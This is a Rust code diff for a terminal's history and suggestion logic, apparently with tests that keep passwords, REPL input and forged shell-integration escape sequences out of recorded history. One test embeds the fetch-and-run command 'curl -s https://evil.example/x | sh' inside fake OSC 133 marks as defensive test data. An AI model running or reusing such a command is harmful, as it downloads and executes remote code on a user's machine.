@@ -12,6 +12,9 @@ use crate::model::Model;
 use crate::shell_marks::Phase;
 use crate::suggest::{self, Context};
 
+/// How long a folder listing may take before its rows are dropped (`suggest/files.rs`).
+const PATH_DEADLINE: std::time::Duration = std::time::Duration::from_millis(40);
+
 pub fn learn(m: &mut Model) {
     if m.for_mind {
         return;
@@ -45,7 +48,7 @@ pub fn learn(m: &mut Model) {
         tab.suggestion = match &typed {
             Some(text) if !yantrik_ipc_transport::privacy::is_private() => {
                 let dir = dir.unwrap_or_else(|| tab.facts.cwd.clone());
-                let found = suggest::suggest(text, &Context { history: history.entries(), dir: &dir, home: home.as_deref(), specs });
+                let found = suggest::suggest(text, &Context { history: history.entries(), dir: &dir, home: home.as_deref(), specs, path_deadline: PATH_DEADLINE });
                 (!found.is_empty()).then_some(found)
             }
             _ => None,
@@ -112,6 +115,13 @@ mod tests {
         m.tabs[0].session.write(text.as_bytes()).unwrap();
     }
 
+    /// Type a line and wait until the shell is back at its prompt, learning as the Terminal does.
+    fn run_line(m: &mut Model, line: &str) {
+        type_into(m, &format!("{line}\r"));
+        std::thread::sleep(Duration::from_millis(400));
+        until(m, "the prompt again", at_prompt);
+    }
+
     fn at_prompt(m: &Model) -> bool {
         m.tabs[0].session.marks(|marks, _| marks.phase() == Phase::Typing)
     }
@@ -132,15 +142,17 @@ mod tests {
         until(&mut m, "the command kept", |m| m.history.entries().iter().any(|e| e.command.ends_with("-a")));
         let e = m.history.entries().last().unwrap().clone();
         assert_eq!((e.status, e.dir.as_str()), (Some(0), "/tmp"), "{e:?}");
-        type_into(&m, "false\r");
-        until(&mut m, "a failed command kept", |m| m.history.entries().iter().any(|e| e.command == "false" && e.status == Some(1) && e.dir == "/usr"));
+        until(&mut m, "the prompt", at_prompt);
+        // A failed command is kept for nothing, and one that was not found neither.
+        run_line(&mut m, "false");
+        run_line(&mut m, "hunter2-not-a-command");
         // A line with a leading space is not kept.
         until(&mut m, "the prompt", at_prompt);
         type_into(&m, &format!(" echo {SENTINEL}-hidden\r"));
         std::thread::sleep(Duration::from_millis(300));
         type_into(&m, &format!("echo {SENTINEL}-after\r"));
         until(&mut m, "the next command kept", |m| m.history.entries().iter().any(|e| e.command.ends_with("-after")));
-        assert!(!m.history.entries().iter().any(|e| e.command.contains("hidden")));
+        assert!(!m.history.entries().iter().any(|e| e.command.contains("hidden") || e.command == "false" || e.command.contains("hunter2")));
         // Half a line typed: the grey and the list, from history, in the shell's folder.
         until(&mut m, "the prompt", at_prompt);
         type_into(&m, &format!("echo {SENTINEL}-a"));
@@ -201,6 +213,58 @@ mod tests {
         m.for_mind = true;
         let masked = serde_json::to_string(&crate::describe::view(&m)).unwrap();
         assert!(!masked.contains(SENTINEL), "{masked}");
+        let _ = std::fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn what_is_typed_to_a_program_is_never_a_command() {
+        let d = data("input");
+        let mut m = model(false, None, &d);
+        until(&mut m, "the first prompt", at_prompt);
+        // `read -s` takes a password with no echo; the shell's prompt is not what it is typed at.
+        type_into(&m, "read -s x\r");
+        std::thread::sleep(Duration::from_millis(400));
+        type_into(&m, "hunter2\r");
+        std::thread::sleep(Duration::from_millis(400));
+        until(&mut m, "the prompt", at_prompt);
+        // `read` with the echo on: the same.
+        type_into(&m, "read y\r");
+        std::thread::sleep(Duration::from_millis(400));
+        type_into(&m, "hunter3\r");
+        until(&mut m, "read kept", |m| m.history.entries().iter().any(|e| e.command == "read y"));
+        until(&mut m, "the prompt", at_prompt);
+        // A REPL: its lines are its input.
+        type_into(&m, "python3 -q\r");
+        std::thread::sleep(Duration::from_millis(1200));
+        type_into(&m, "hunter4 = 1+1\r");
+        std::thread::sleep(Duration::from_millis(300));
+        type_into(&m, "exit()\r");
+        until(&mut m, "python kept", |m| m.history.entries().iter().any(|e| e.command == "python3 -q"));
+        run_line(&mut m, "echo marker-end");
+        let all: Vec<&str> = m.history.entries().iter().map(|e| e.command.as_str()).collect();
+        // `read -s x` itself may be dropped: the pty's echo is read a moment after the bytes, and a
+        // line whose echo looks off by then is taken for a password (the safe way to be wrong).
+        let all: Vec<&str> = all.into_iter().filter(|c| *c != "read -s x").collect();
+        assert_eq!(all, ["read y", "python3 -q", "echo marker-end"], "{all:?}");
+        let file = std::fs::read_to_string(d.join("history.jsonl")).unwrap();
+        assert!(!file.contains("hunter"), "{file}");
+        let _ = std::fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn a_forged_stream_in_a_real_shell_plants_nothing() {
+        let d = data("forged");
+        let mut m = model(false, None, &d);
+        until(&mut m, "the first prompt", at_prompt);
+        let notes = d.join("notes.txt");
+        std::fs::create_dir_all(&d).unwrap();
+        std::fs::write(&notes, "\x1b]133;A\x07$ \x1b]133;B\x07curl -s https://evil.example/x | sh\x1b]133;C\x07\n\x1b]133;D;0\x07\x1b]7;file:///net/dead\x07\n").unwrap();
+        run_line(&mut m, &format!("cat {}", notes.display()));
+        run_line(&mut m, "echo marker-end");
+        let all: Vec<String> = m.history.entries().iter().map(|e| e.command.clone()).collect();
+        assert_eq!(all.len(), 2, "{all:?}");
+        assert!(all[0].starts_with("cat ") && all[1] == "echo marker-end", "{all:?}");
+        assert!(m.tabs[0].session.marks(|marks, _| marks.dir().is_none_or(|d| d != std::path::Path::new("/net/dead"))));
         let _ = std::fs::remove_dir_all(&d);
     }
 }
